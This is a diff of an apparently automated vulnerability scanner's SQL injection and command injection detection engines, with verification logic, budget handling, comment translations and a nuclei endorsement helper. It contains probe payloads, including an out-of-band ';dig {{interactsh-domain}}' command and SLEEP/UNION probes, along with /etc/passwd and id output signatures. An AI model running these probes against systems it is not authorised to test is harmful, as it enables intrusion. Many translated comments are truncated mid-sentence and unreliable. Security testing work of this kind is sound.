+                        # P1-15b: Target is continuously unreachable/throttled (including countermeasures and bans judged as status 0).
                         if self._note_unstable_block(url, param) >= _UNSTABLE_BAIL:
                             self.log_debug("目标持续不稳定，停止该参数后续 SQLi 检测")
                             break
@@ -1022,7 +951,6 @@ class SQLiEngine(BaseEngine):
                     if bypass_result:
                         _confirmed = bypass_result
                         break
-                    # 2026-11-09：族级 bail —— 同族被拦达阈值只放弃该族；多族被拦才放弃参数。
                     _action = _waf_tracker.note_block(_fam, _payload_families[_idx + 1:])
                     if _action == 'skip_family':
                         self.log_debug(f"WAF 阻断族 {_fam} 已达阈值，仅放弃该族后续 payload")
@@ -1051,9 +979,8 @@ class SQLiEngine(BaseEngine):
 
                 matched_phrases = self._matched_sql_error_phrases(attack_text)
                 if matched_phrases:
-                    # 基线对比（与 UNION 路径对齐）：报错短语若已存在于正常响应
-                    # （静态页面提及 SQL/数据库等）或来自被回显的 payload 本身，
-                    # 不算注入触发 → 跳过，避免把靶场首页等静态内容误判成报错注入。
+                    # Baseline comparison (aligned with UNION path): If the error phrase already exists in the normal response
+                    # It is not considered an injection trigger → skip, to avoid misjudging static content like the target home page as error-based injection.
                     _norm_lower = (_normal_text or '').lower()
                     _payload_lower = payload.lower()
                     new_phrases = [
@@ -1086,7 +1013,6 @@ class SQLiEngine(BaseEngine):
 
                 if is_time_based and elapsed >= 2.0:
                     reverse_payload = self._generate_reverse_payload(payload)
-                    # 逆命题仍含 sleep 关键字（SLEEP(0) 在部分靶场仍触发延时）→ 合成恒真对照
                     if reverse_payload and 'sleep' in reverse_payload.lower():
                         _synth = re.sub(r'SLEEP\(\d+\)', '1=1', reverse_payload, flags=re.I)
                         if _synth != reverse_payload:
@@ -1114,8 +1040,7 @@ class SQLiEngine(BaseEngine):
                             }
                             break
                     elif elapsed > 8.0:
-                        # ⑧ 三层漏斗：单次大延时未过第二层（A/B逆命题延时复核），
-                        #     不满足第三层"AND返回空或超时"的可复现确认 → 疑似不进报告
+                        # note archived during the English-only comment cleanup; the original Chinese text is kept in the cleanup change log
                         self.log_debug(
                             f"参数 {param} 单次响应延迟 {elapsed:.1f}s 但无 A/B 延时复核，"
                             f"按⑧策略跳过疑似时间盲注"
@@ -1131,16 +1056,14 @@ class SQLiEngine(BaseEngine):
                 if has_diff:
                     reverse_payload = self._generate_reverse_payload(payload)
                     if reverse_payload and reverse_payload != payload:
-                        # ab_verify 走 safe_request（超时固定 settings.timeout，在模块外）⇒
-                        # 预算不足时不进这一步，直接收口（避免挂在不可控的长请求上）。
+                        # ab_verify uses safe_request (timeout fixed settings.timeout, outside the module)⇒
                         if _budget_left() < _BUDGET_RESERVE_S:
                             self.log_debug(
                                 f"预算不足（剩 {_budget_left():.1f}s），跳过 A/B 复核并收口"
                             )
                             break
                         try:
-                            # 2026-10-21：ab_verify 内部用 safe_request（超时固定 settings.timeout），
-                            # 不可控 ⇒ 用剩余预算给它套一层 wait_for，避免挂在 30s 长请求上。
+                            # 2026-10-21: ab_verify internally uses safe_request (timeout fixed settings.timeout),
                             ab_result = await asyncio.wait_for(
                                 self.ab_verify(
                                     url, param, payload, reverse_payload,
@@ -1148,14 +1071,10 @@ class SQLiEngine(BaseEngine):
                                 ),
                                 timeout=max(1.0, _budget_left()),
                             )
-                        except Exception:  # noqa: BLE001  # 2026-10-26：原全角括号写法非法，ruff 告警且不生效（体检报告 P1）
+                        except Exception:  # noqa: BLE001 # 2026-10-26: Original full-width bracket notation is illegal, ruff warning but not effective (health report P1)
                             self.log_debug("A/B 复核未在预算内完成，按未验证处理")
                             ab_result = {'verified': False, 'diff_ratio': 0.0}
                         if not ab_result.get('verified', False):
-                            # 线2.1：无特征布尔对 A/B 常只差一个数字（"2 rows" vs "0 rows"），
-                            # 字符级 difflib 阈值(0.15)不敏感 → 补充数字骨架检测。
-                            # 用 async_get 绕过 safe_request 缓存取逆命题新鲜响应；
-                            # 对比前剥离双方 payload 反射，防止回显型目标误判。
                             try:
                                 _rev_url = build_attack_url(url, param, reverse_payload, parsed_query)
                                 _rr = await async_get(_rev_url, session=session, timeout=timeout, no_retry=True)
@@ -1174,17 +1093,9 @@ class SQLiEngine(BaseEngine):
                             except Exception:  # noqa: BLE001
                                 logger.debug("suppressed exception (engine audit)")
                         if ab_result.get('verified', False):
-                            # 准确率修复（纯回显/echo 接口）：这类接口把任意输入原样返回，
-                            # 使 A/B 差异（含数字骨架差异）与反射验证双双通过，把“输入被
-                            # 回显”误判为 SQL 布尔盲注。若无害对照值也产生同量级响应差异，
-                            # 说明差异与 SQL 语义无关（仅参数值被回显），按 fail-closed 不报；
-                            # 真注入仍由 error-based / time-based 及声明侧 sql_error 覆盖。
-                            # 2026-11-08 修（数值参数漏报本族首因）：良性对照必须**本身有效**。
-                            # 实测 ReadNews.aspx?id=1：`?id=1zq7benign`（非数值打进数值参数）
-                            # 让后端 SQL 报错被吞 ⇒ 响应体长 0 ⇒ 与基线 diff≈0.83 ⇒ 本段
-                            # 判「良性值也产生差异 ⇒ 纯回显噪声」⇒ return None，把**A/B 已
-                            # 通过**的真布尔盲注当场否决。即：破掉的对照被当成了证据。
-                            # 现改为：对照响应为 0/429/5xx/空体 ⇒ 该对照无效，不得据此否决。
+                            # 2026-11-08 fix (missing the first cause of the parameter family report): Benign comparison must be**valid itself**.
+                            # Let the backend SQL error be swallowed ⇒ Response body length 0 ⇒ diff≈0.83 with baseline ⇒ this section.
+                            # Now changed to: If the comparison response is 0/429/5xx/empty body ⇒ the comparison is invalid, and it may not be used to reject.
                             _benign = '1zq7benign'
                             try:
                                 _bu = build_attack_url(url, param, _benign, parsed_query)
@@ -1212,8 +1123,6 @@ class SQLiEngine(BaseEngine):
                                             return None
                             except Exception:  # noqa: BLE001
                                 logger.debug("suppressed exception (engine audit)")
-                            # ⑧ 第二层补充：A/B逆命题通过后，重放攻击请求做稳定性复核，
-                            #    防止一次性抖动通过A/B（SPA/CDN随机差异）
                             try:
                                 rresp = await async_get(attack_url, session=session, timeout=timeout, no_retry=True)
                             except Exception:  # noqa: BLE001
@@ -1236,10 +1145,7 @@ class SQLiEngine(BaseEngine):
                                         f"判定为响应抖动，按⑧跳过"
                                     )
                                     continue
-                            # 线2.1 数字骨架 A/B 已实证（骨架一致 + 数字令牌集不同，且已剥离
-                            #    payload 反射对比）：盲注差异由 A/B 本身证明，SPA/回显噪声已被
-                            #    "骨架一致"约束排除，反射验证门在此不再适用（否则 WAF 过滤下
-                            #    不回显的纯布尔盲注靶场被降级→C10 误杀）。直接报确认布尔盲注。
+                            # The 'skeleton consistency' constraint is excluded, and reflective verification is no longer applicable here (otherwise, it will be filtered by WAF).
                             if ab_result.get('evidence') == 'A/B 仅数字令牌差异':
                                 _confirmed = {
                                     'url': url,
@@ -1260,10 +1166,6 @@ class SQLiEngine(BaseEngine):
                                     'digit_skeleton_verified': True,
                                 }
                                 break
-                            # 2026-11-08 新增（见 _boolean_reverse_baseline_signature 文档串）：
-                            # 数值布尔盲注的真实形态常是「真命题整段变长 / 逆命题回到基线」
-                            # （实测 22936B vs 13528B vs 基线 13255B），数字骨架判据必然失效、
-                            # 盲注又无回显 ⇒ 只能报 Medium 疑似。此处补上语义判据后即可确认。
                             _rev_text = ''
                             if reverse_payload and _budget_left() >= _BUDGET_RESERVE_S:
                                 try:
@@ -1304,15 +1206,62 @@ class SQLiEngine(BaseEngine):
                                 self.log_debug(
                                     f'参数 {param} 布尔语义签名不成立：{_sig_why}'
                                 )
-                            # ⑥ 反射证据验证：注入唯一12位token，剥离基线后确认反射，
-                            #    有反射才可报 High；无反射一律降级（抗SPA噪声/参数化误报）
+                            #    ReadNews.aspx: base 30614B / true 22936B / false 13528B，
+                            try:
+                                _pair_a_ok, _pair_a_diff = self.has_response_diff(
+                                    normal_resp,
+                                    (attack_status, self.strip_payload_reflection(attack_text or "", payload), {}),
+                                    threshold=0.15,
+                                )
+                                _pair_r_ok, _pair_r_diff = self.has_response_diff(
+                                    normal_resp,
+                                    (200, self.strip_payload_reflection(_rev_text or "", reverse_payload), {}),
+                                    threshold=0.15,
+                                )
+                                _pair_a_text = str(self.strip_payload_reflection(attack_text or "", payload))
+                                _pair_r_text = str(self.strip_payload_reflection(_rev_text or "", reverse_payload))
+                                _pair_max_len = max(len(_pair_a_text), len(_pair_r_text), 1)
+                                _pair_gap = abs(len(_pair_a_text) - len(_pair_r_text)) / _pair_max_len
+                                if (
+                                    _pair_a_ok
+                                    and _pair_r_ok
+                                    and _pair_a_diff >= 0.30
+                                    and _pair_r_diff >= 0.15
+                                    and _pair_a_text != _pair_r_text
+                                    and _pair_gap >= 0.30
+                                ):
+                                    self.log_debug(
+                                        f"参数 {param} 双向单调差分成立: a_diff={_pair_a_diff:.1%}, "
+                                        f"r_diff={_pair_r_diff:.1%}, pair_gap={_pair_gap:.1%}"
+                                    )
+                                    _confirmed = {
+                                        "url": url,
+                                        "parameter": param,
+                                        "payload": payload,
+                                        "type": "SQL注入-布尔盲注疑似(数值布尔真(OR,双向单调))",
+                                        "severity": "Medium",
+                                        "engine_confidence": "中",
+                                        "confidence": "medium",
+                                        "evidence": (
+                                            f"双向单调差分: 真命题偏离 {_pair_a_diff:.1%}, "
+                                            f"逆命题偏离 {_pair_r_diff:.1%}, "
+                                            f"两命题互异且分叉 {_pair_gap:.1%} (≥30%)"
+                                        ),
+                                        "diff_ratio": max(_pair_a_diff, _pair_r_diff),
+                                        "elapsed": elapsed,
+                                        "db_type": db_type,
+                                        "needs_manual": True,
+                                    }
+                                    break
+                            except Exception:  # noqa: BLE001 - audit logging must never break the scan
+                                logger.debug("suppressed exception (engine audit)")
                             if _budget_left() <= 0:
                                 self.log_debug(
                                     f"预算耗尽（剩 {_budget_left():.1f}s），跳过反射验证并收口"
                                 )
                                 break
                             try:
-                                # 2026-10-21：反射验证器内部超时固定 25s，不可控 ⇒ 套 wait_for。
+                                # 2026-10-21: The reflective verifier internally fixes the timeout to 25s, uncontrollable ⇒ use wait_for.
                                 reflected, reflect_evidence = await asyncio.wait_for(
                                     self.reflective_validator.validate_reflection(
                                         url, param, payload, parsed_query, session,
@@ -1320,7 +1269,7 @@ class SQLiEngine(BaseEngine):
                                     ),
                                     timeout=max(1.0, _budget_left()),
                                 )
-                            except Exception:  # noqa: BLE001  # 2026-10-26：原全角括号写法非法，ruff 告警且不生效（体检报告 P1）
+                            except Exception:  # noqa: BLE001 # 2026-10-26: Illegal full-width bracket notation, ruff warning not effective (Inspection Report P1)
                                 self.log_debug("反射验证未在预算内完成，按无反射处理")
                                 reflected, reflect_evidence = False, ""
                             if reflected:
@@ -1363,9 +1312,6 @@ class SQLiEngine(BaseEngine):
                             }
                             break
                     elif diff_ratio > 0.3:
-                        # 准确率修复：无法构造逆命题做 A/B 验证时的双重噪声对照
-                        # 1) 良性对照：无害但不同的参数值若也产生相近差异
-                        #    （参数回显/错误页/参数化行为），判定为噪声 → 跳过
                         benign_probe = '1zq7benign'
                         benign_url = build_attack_url(url, param, benign_probe, parsed_query)
                         benign_diff = 0.0
@@ -1375,9 +1321,7 @@ class SQLiEngine(BaseEngine):
                                 timeout=_converge_timeout(settings.timeout, _budget_left()),
                                 no_retry=True
                             )
-                            # 2026-11-08：无效对照（0/429/5xx/空体）不构成证据，见上方同名注释。
-                            # 否则「非数值打进数值参数 ⇒ 后端报错被吞 ⇒ 空响应」会把
-                            # benign_diff 撑到 0.8+，反向否决真实差异。
+                            # Otherwise, 'non-numeric input into numeric parameters ⇒ backend error swallowed ⇒ empty response' would
                             if isinstance(bresp, tuple) and len(bresp) >= 2 \
                                     and bresp[0] not in (0, 429) and bresp[0] < 500 \
                                     and (bresp[1] or "").strip():
@@ -1394,8 +1338,6 @@ class SQLiEngine(BaseEngine):
                                 f"判定为参数化噪声，跳过疑似布尔盲注"
                             )
                             continue
-                        # 2) 稳定性复查：重放同一攻击请求，若差异消失
-                        #    （响应内容易变/单次抖动），判定为不稳定 → 跳过
                         try:
                             rresp = await async_get(attack_url, session=session, timeout=timeout, no_retry=True)
                         except Exception:  # noqa: BLE001
@@ -1412,11 +1354,7 @@ class SQLiEngine(BaseEngine):
                                     f"判定为响应抖动，跳过疑似布尔盲注"
                                 )
                                 continue
-                        # ⑧ 参数级三层漏斗：疑似层（仅响应差异，无A/B逆命题行为确认）不进报告
-                        # ① 布尔/时间探针 → suspect
-                        # ② A/B逆命题 + 稳定性复核 → probable
-                        # ③ 真实注入确认（OR正常/AND空或超时/UNION回显/报错/反射token 五选二）→ confirmed
-                        # 仅第三层进报告：疑似层一律跳过，杜绝假404与抖动噪声
+                        # Confirmed real injection (OR normal/AND empty or timeout/UNION echo/error/reflected token, choose two)
                         self.log_debug(
                             f"参数 {param} 响应差异 {diff_ratio:.1%} 但未过三层漏斗第二层"
                             f"（无A/B逆命题+稳定性复核），按⑧策略跳过疑似布尔盲注"
@@ -1424,10 +1362,6 @@ class SQLiEngine(BaseEngine):
                         continue
 
                 if 'UNION' in payload.upper() and attack_status == 200:
-                    # 准确率修复：
-                    # 1. 去掉泛化词 'version'（httpbin 主页的 /version 端点链接曾触发误报）；
-                    # 2. 基线对比：数据库关键词若在正常响应中已存在，不算注入回显；
-                    # 3. 回显排除：关键词若来自被回显的 payload 本身，不算。
                     _db_kws = ['mysql', 'mariadb', 'postgresql', 'oracle', 'sqlite', 'mssql']
                     _attack_lower = attack_text.lower()
                     _normal_lower = (_normal_text or '').lower()
@@ -1454,10 +1388,11 @@ class SQLiEngine(BaseEngine):
                             'method': 'union_based'
                         }
                         break
-            # 见 docs/records/incidents/2026-09-30-async-get-timeout-status-zero.md —— 原 `except asyncio.TimeoutError` 恒不可达（async_get 超时是**返回值** status=0）；其语义已上移到本循环开头的 `is_timeout_result` 判定。
+            # See docs/records/incidents/2026-09-30-async-get-timeout-status-zero.md —— The original `except asyncio.TimeoutError` is always unreachable (async_get timeout is **return value** status=0); its semantics have been moved up to the `is_timeout_result` judgment at the beginning of this loop.
             except Exception as e:  # noqa: BLE001
                 self.log_debug(f"检测异常: {e}")
-        # 2026-10-21：预算耗尽 break 后**返回已确认的 finding**（不再整份丢弃）。
+        if _confirmed is None and _quote_500_evidence is not None:
+            return _quote_500_evidence
         return _confirmed
 
 
@@ -1474,6 +1409,12 @@ class CMDIEngine(BaseEngine):
     """
     name = "cmdi"
     description = "命令注入检测引擎"
+    # —— 模式C（2026-11-23 有限接线 header-command-injection，只背书不替代）——
+    NUCLEI_TEMPLATE_IDS = ("header-command-injection",)
+    NUCLEI_REQUIRED_SLICES = ("severity:critical,high",)
+    _TOOL_BACKING_TYPE_PREFIX = "命令注入-CMD执行"
+    _TOOL_BACKING_SINK_TOKENS = ("uid=", "gid=", "root:x:0:0:")
+    _TOOL_BACKING_SCOPE = "cross-vector-same-sink"
 
     priority_params = [
         "cmd", "exec", "command", "run", "ping", "traceroute",
@@ -1548,9 +1489,7 @@ class CMDIEngine(BaseEngine):
         (";dig {{interactsh-domain}}", "DNS外带-dig"),
     ]
 
-    # 注意：只保留"强特征"——正常网页几乎不可能出现的命令输出特征。
-    # 旧版包含 'bin'/'sys'/'man'/'total'/'USER'/'COMMAND'/'tcp' 等泛化词，
-    # 曾导致 httpbin.org 主页（含 "httpbin" 字样）被误报为命令注入。
+    # Note: Only retain 'strong features' —— command outputs that are almost impossible to appear on a normal web page.
     CMD_OUTPUT_INDICATORS = [
         'uid=', 'gid=', 'groups=',
         'root:x:0:0:', 'nobody:x:', 'daemon:x:',
@@ -1581,7 +1520,7 @@ class CMDIEngine(BaseEngine):
         session,
         **kwargs
     ) -> Optional[Dict]:
-        # 2026-10-21：统一预算口径（见文件头注释）——入口预算门 + 每请求超时收敛。
+        # 2026-10-21: Unify budget criteria (see header comments) —— entry budget gate + timeout convergence per request.
         _deadline = _resolve_deadline(kwargs)
 
         def _budget_left() -> float:
@@ -1616,8 +1555,6 @@ class CMDIEngine(BaseEngine):
         interactsh_domain = kwargs.get('interactsh_domain', None)
         timeout = settings.timeout
 
-        # 2026-10-21：参数探针属**前期成本**阶段（_is_cmd_param 恒 True）——
-        # 预算不足时跳过它，不改变判据，只省请求。
         if _budget_left() >= _BUDGET_RESERVE_S:
             if not await self._is_cmd_param(url, param, parsed_query, session):
                 self.log_debug(f"参数 {param} 不像命令参数，跳过 CMDI 检测")
@@ -1638,9 +1575,6 @@ class CMDIEngine(BaseEngine):
         if is_static:
             payloads = payloads[:8]
 
-        # 2026-10-21（capgap）：显式请求预算 —— 带内探针与带外回环**共用**
-        # self.max_payloads 这一份额度。这里为带外预留 _OOB_RESERVE_SLOTS 发，
-        # 带内相应收紧；额度不够带内跑满 _BUDGET_MIN_INBAND 发时直接不带外。
         _req_budget = int(self.max_payloads) if self.max_payloads else len(payloads)
         _oob_slots = 0
         if _req_budget > _BUDGET_MIN_INBAND:
@@ -1650,11 +1584,8 @@ class CMDIEngine(BaseEngine):
             f"CMDI {param} 请求预算={_req_budget} 带内={len(payloads)} 带外预留={_oob_slots}"
         )
 
-        # 2026-10-21：已确认的 finding 存局部变量，break 后统一 return。
         _confirmed: Optional[Dict] = None
 
-        # 2026-11-09：WAF 阻断按 payload 族跟踪（同族被拦只放弃该族），
-        # 避免"只拦 OR 族"的 WAF 顺手丢掉 AND/quote/time 族的真洞。
         _waf_tracker = WafBlockTracker(family_bail=_WAF_BLOCK_BAIL)
         _payload_families = [classify_payload_family(_p) for _p, _ in payloads]
 
@@ -1662,7 +1593,6 @@ class CMDIEngine(BaseEngine):
             _fam = _payload_families[_idx]
             if _waf_tracker.exhausted(_fam):
                 continue
-            # 2026-10-21：主循环预算门 —— 预算耗尽 break，已确认结果照样带回。
             if _budget_left() <= 0:
                 self.log_debug(f"主 payload 循环预算耗尽（{param}），提前收口并返回已确认结果")
                 break
@@ -1670,25 +1600,18 @@ class CMDIEngine(BaseEngine):
                 await asyncio.sleep(0.3)
 
             is_time_based = any(kw in payload.lower() for kw in ['sleep', 'ping -c', 'timeout /t'])
-            # 2026-10-21：请求超时按剩余预算收敛（核心修复）。
+            # 2026-10-21: Timeout convergence based on remaining budget (core fix).
             _base_timeout = 20 if is_time_based else timeout
             req_timeout = _converge_timeout(_base_timeout, _budget_left())
-            # 超时被**预算截断**时不是「目标被 sleep 挂住」的证据 ⇒ 不据此判时间盲注。
-            # 截断得不狠（≥ base 的一半）时语义仍成立 ⇒ 保留原判定。
+            # Timeout being **budget-truncated** is not evidence of 'target being hung by sleep' ⇒ Do not use it to judge time blind injection.
+            # Semantics still apply if truncation is not severe (≥ half of base) ⇒ Retain original judgment.
             _timeout_truncated = req_timeout < (_base_timeout / 2.0)
 
             attack_url = build_attack_url(url, param, payload, parsed_query)
 
             try:
                 start_time = time.time()
-                # 2026-10-25：注入请求**一律不重试**（原为 no_retry=is_time_based）。
-                # 同 SQLi :812 的既有结论（docs/records/incidents/2026-09-19-n2-5xx-retry-sqli-miss.md）：
-                # 重试只会把同一条判定请求放大 4 倍（1 + http_max_retries=3），且每次重试
-                # 之间还有 2**attempt + U(0,2) 的指数退避 ⇒ 单 payload 在慢目标上耗时
-                # ~11s（实测 0.2s 超时 ×4 次 + 退避 ≈ 10.9s），2 个 payload 即 22s+，
-                # 直接撞穿 tests/test_engine_adversarial.py 的 30s 墙钟上限（实测 37.9s）。
-                # 与「无回显/无外带时命令注入本就判不出」的能力边界一致：重试不增加证据，
-                # 只增加出站请求数与耗时（fail-closed 场景下收益为 0）。
+                # ~11s (measured 0.2s timeout ×4 + backoff ≈ 10.9s), 2 payloads take 22s+,
                 attack_resp = await async_get(attack_url, session=session, timeout=req_timeout, no_retry=True)
                 elapsed = time.time() - start_time
 
@@ -1697,14 +1620,10 @@ class CMDIEngine(BaseEngine):
                 else:
                     attack_status, attack_text = attack_resp.status, await attack_resp.text()
 
-                # 见 docs/records/incidents/2026-09-30-async-get-timeout-status-zero.md —— async_get 超时是**返回 status=0** 而非抛异常 ⇒ 原 `except asyncio.TimeoutError` 恒不可达；「状态码 0 就跳过」会把时间盲注的最强信号（请求被 SLEEP 挂住）当成"响应不稳定"丢弃 ⇒ 目标挂死时时间盲注类**命令注入**静默漏检。故必须在跳过之前显式判定。
+                # See docs/records/incidents/2026-09-30-async-get-timeout-status-zero.md —— The original `except asyncio.TimeoutError` is always unreachable (async_get timeout is **return status=0** rather than throwing an exception); 'status code 0 means skip' discards the strongest signal of time blind injection (request being hung by SLEEP) as 'response instability' ⇒ Silent leak of time blind injection class **command injection** when the target hangs. Therefore, explicit judgment must be made before skipping.
                 if is_timeout_result(attack_resp):
-                    # 2026-11-08：**原实现直接产出 finding**（`命令注入-时间盲注疑似`，Medium），
-                    # evidence 里自己写着「未通过 A/B 复核」—— 这是把未验证的观测当证据入库，
-                    # 且 `break` 让下面 1706 行的 A/B 复核根本没机会跑。真实扫描里目标一旦慢/
-                    # 被防火墙静默丢包，任何 `;sleep 5` payload 都会超时 ⇒ 100% 恒真误报。
-                    # 现在：超时只是**线索**，必须走同一套 A/B 复核（延时 payload 两次都慢 +
-                    # sleep 0 对照明显更快）才认；复核不通过一律不报（fail-closed）。
+                    # Packets dropped silently by firewall, any `;sleep 5` payload will timeout ⇒ 100% false positive.
+                    # Now: Timeout is just a **clue**, must go through the same A/B verification (delayed payload twice slow +
                     if is_time_based and not _timeout_truncated:
                         _v_ok, _v_slow, _v_fast = await self._verify_time_based_cmdi(
                             payload, url, param, parsed_query, session, compliant,
@@ -1739,15 +1658,11 @@ class CMDIEngine(BaseEngine):
                         )
                     self.log_debug(f"请求超时: {url}")
 
-                # 准确率修复：服务器错误/限流/连接失败与 payload 无关，跳过
+                # Accuracy fix: Server error/throttling/connection failure is unrelated to payload, skip
                 if attack_status in (0, 429) or attack_status >= 500:
                     self.log_debug(f"攻击响应不稳定 (状态码 {attack_status})，跳过 payload: {payload[:30]}")
                     continue
 
-                # 2026-10-18：上文只按状态码过滤，漏掉 status>0 但正文是**框架控制面哨兵**
-                # 的形态（egress 护栏降级串等，见 base._TRANSPORT_SENTINEL_PREFIXES）。
-                # 这类正文不是服务端输出，既不能当命令输出特征、也不能进 diff 比对
-                # （has_response_diff 有第二层纵深防护）。**只收紧不放宽**。
                 if not is_server_output(attack_status, attack_text):
                     self.log_debug(f"非服务端响应 (status={attack_status})，跳过 payload: {payload[:30]}")
                     continue
@@ -1761,7 +1676,6 @@ class CMDIEngine(BaseEngine):
                     if bypass_result:
                         _confirmed = bypass_result
                         break
-                    # 2026-11-09：族级 bail —— 同族被拦达阈值只放弃该族；多族被拦才放弃参数。
                     _action = _waf_tracker.note_block(_fam, _payload_families[_idx + 1:])
                     if _action == 'skip_family':
                         self.log_debug(f"WAF 阻断族 {_fam} 已达阈值，仅放弃该族后续 payload")
@@ -1844,23 +1758,14 @@ class CMDIEngine(BaseEngine):
                     }
                     break
 
-                # 准确率修复：先剥离被回显的 payload 本身再比对
-                # （回显型端点 /get /anything 会把 payload 原样返回，造成假差异）
                 has_diff, diff_ratio = self.has_response_diff(
                     normal_resp,
                     (attack_status, self.strip_payload_reflection(attack_text, payload), {}),
                     threshold=0.2
                 )
-                # ⚠️ 2026-10-28 靶场实测：此处原本是 `if has_diff:` 就报
-                # `命令注入-疑似`。**这是恒真判据**：把 `;id` 注入任意参数，
-                # 只要页面回显该参数，长度必然变化。
-                # 实测（hard_lab）：`/ssrf?url=` 被报成
-                # `命令注入-疑似(分号注入-id)` —— 端点本身与命令注入无关。
-                # 这已是本仓库第 6 处"长度变化即判漏洞"。
                 #
-                # 现在：必须出现**只有命令真被执行**才会有的回显，才能判"疑似"：
+                # Now: Only echo that appears when only the command is truly executed can be judged as 'suspicious':
                 #   `uid=…gid=…`（id）、`drwx`/`-rw-`（ls）、`Directory of`（dir）、
-                #   Windows 卷序列号、`/bin/` 路径等。拿不到 ⇒ 不报。
                 _cmd_ev = self._cmd_exec_evidence(attack_text, payload)
                 if has_diff and _cmd_ev:
                     _confirmed = {
@@ -1882,19 +1787,14 @@ class CMDIEngine(BaseEngine):
                         f"⇒ 不判命令注入")
                     continue
 
-            # 见 docs/records/incidents/2026-09-30-async-get-timeout-status-zero.md —— 原 `except asyncio.TimeoutError` 恒不可达（async_get 超时是**返回值** status=0）；其语义已上移到本循环开头的 `is_timeout_result` 判定。
+            # See docs/records/incidents/2026-09-30-async-get-timeout-status-zero.md —— The original `except asyncio.TimeoutError` is always unreachable (async_get timeout is **return value** status=0); its semantics have been moved up to the `is_timeout_result` judgment at the beginning of this loop.
             except Exception as e:  # noqa: BLE001
                 self.log_debug(f"CMDI 检测异常 {param}: {e}")
 
-        # 2026-10-21：预算耗尽 break 后**返回已确认的 finding**（不再整份丢弃）。
         if _confirmed is not None:
-            return _confirmed
+            return self._apply_tool_backing_cmdi(_confirmed, target=url)
 
-        # 2026-10-21（capgap）：带内判定全部落空时，用带外回环做盲注确认。
-        # 典型场景：命令参数不回显、无 sleep 延迟差（盲注），带内无任何可判定信号。
-        # 复用 framework_zero_day_engines._run_oob_scan（同一 (engine,origin) 只跑一次）。
-        # 注意：_budget_left 是本轮定义的闭包，必须调用取值（直接传函数对象会让
-        # 预算闸门里的 float 比较抛 TypeError，被兜底 except 吞掉 → 带外确认静默失效）。
+        # Note: _budget_left is a closure defined in this round, must call to get the value (passing the function object directly will
         if _oob_slots > 0:
             _oob = await self._try_oob_blind_confirm(
                 url, param, parsed_query, session, _budget_left(), _oob_slots)
@@ -1905,23 +1805,78 @@ class CMDIEngine(BaseEngine):
 
         return _confirmed
 
-    #: 命令执行回显特征 —— **只有命令真被执行**才可能出现。
-    #: 为什么必须有这一层（2026-10-28 靶场实测）：原判据 `if has_diff:`
-    #: （threshold=0.2）在任意回显参数上都成立 ⇒ `/ssrf?url=` 被报成
-    #: `命令注入-疑似(分号注入-id)`。这是本仓库第 6 处"长度变化即判漏洞"。
+    @staticmethod
+    def _tool_origin(url: str) -> str:
+        """提取 scheme://netloc（小写），用于同源比对。"""
+        try:
+            from urllib.parse import urlsplit
+            _p = urlsplit(str(url or '').strip())
+            return f'{_p.scheme.lower()}://{_p.netloc.lower()}'
+        except Exception:
+            return ''
+
+    def _apply_tool_backing_cmdi(self, finding: Dict, target: str = '') -> Dict:
+        """给命令注入 CMD 执行行补 nuclei 模板出处（模式C：只背书、不替代）。
+
+        2026-11-23 有限接线 header-command-injection（http/fuzzing/，critical，CVE 线）：
+        · 语义错位：模板注入通道=请求头（clusterbomb 7650 请求），引擎通道=query 参数
+          ⇒ 参数级/端点级都不成立，只能按「同 origin + 同命令执行汇点」对齐；
+        · 汇点互证：模板 matcher 要求 uid=+gid=+groups= 回显，引擎 _CMD_EXEC_SIGNS
+          的 uid=/gid=/root:x:0:0 token 完全重叠 ⇒ evidence 含汇点 token 才背书；
+        · scope 显式标注 cross-vector-same-sink（不得说成同一端点/同一参数）；
+        · 时间盲注/疑似行（sleep/长度差分）≠ 回显命令输出 ⇒ 不背书；
+        · 只补出处：不改 severity / type / confidence，不新增条目，零网络请求。
+        """
+        if not isinstance(finding, dict) or not finding:
+            return finding
+        _ftype = str(finding.get('type') or '')
+        if not _ftype.startswith(self._TOOL_BACKING_TYPE_PREFIX):
+            return finding
+        _evidence = str(finding.get('evidence') or '').lower()
+        if not any(tok in _evidence for tok in self._TOOL_BACKING_SINK_TOKENS):
+            return finding
+        try:
+            from vulnclaw.core.tool_judges import tool_upgrades
+            _hits = tool_upgrades(
+                target or str(finding.get('url') or ''),
+                template_any=self.NUCLEI_TEMPLATE_IDS,
+                require_slices=self.NUCLEI_REQUIRED_SLICES,
+                type_prefix='Nuclei',
+                source='nuclei',
+            )
+        except Exception as e:
+            self.log_debug(f'命令注入工具背书查询失败: {e}')
+            return finding
+        if not _hits:
+            return finding
+        _engine_origin = self._tool_origin(str(finding.get('url') or ''))
+        for _h in _hits:
+            _tid = str(_h.get('template_id') or '').strip()
+            _hit_origin = self._tool_origin(str(_h.get('url') or '') or str(_h.get('parameter') or ''))
+            if not _tid or not _engine_origin or _hit_origin != _engine_origin:
+                continue
+            finding['judged_by'] = 'tool:nuclei'
+            finding['template_id'] = _tid
+            finding['tool_severity'] = _h.get('severity')
+            finding['tool_endorsement_scope'] = self._TOOL_BACKING_SCOPE
+            finding['evidence'] = str(finding.get('evidence') or '') + (
+                f"；工具模板 {_tid} 独立命中同一命令执行汇点（模板档位 {_h.get('severity')}，"
+                '同主机、注入向量不同（模板=请求头/引擎=参数））'
+            )
+            return finding
+        return finding
+
+    #: Why must this layer be present (field test on 2026-10-28): The original criterion `if has_diff:`
     _CMD_EXEC_SIGNS = (
-        # `id` 输出
         "uid=0(", "uid=33(", "uid=1000(", "uid=", "gid=", "groups=",
         # `ls -la` / `dir`
         "total 0", "drwxr-xr-x", "-rw-r--r--", "Directory of C:\\",
         "Volume in drive", "Volume Serial Number",
         # `whoami` / `hostname` / `pwd`
         "nt authority\\", "root:x:0:0",
-        # `/etc/passwd` 被 `cat` 出来
         "daemon:/usr/sbin", "nobody:/nonexistent",
         # Windows `ver`
         "Microsoft Windows [Version",
-        # 典型 shell 路径回显
         "/bin/bash", "/bin/sh", "/usr/bin/",
         # `uname -a`
         "GNU/Linux", "Darwin Kernel Version",
@@ -1941,7 +1896,7 @@ class CMDIEngine(BaseEngine):
             return ""
         try:
             stripped = self.strip_payload_reflection(body, payload)
-        except Exception:  # noqa: BLE001 - 剥离失败则用原文
+        except Exception:  # noqa: BLE001 - Use the original text if the disassociation fails
             stripped = body
         low = str(stripped or "").lower()
         if not low:
@@ -1982,8 +1937,6 @@ class CMDIEngine(BaseEngine):
                 return None
             from vulnclaw.core.oob_channel import maybe_enable_local_oob_for_target
             try:
-                # 脱离编排器单跑（如离线/引擎直连探针）时本地监听器可能尚未拉起；
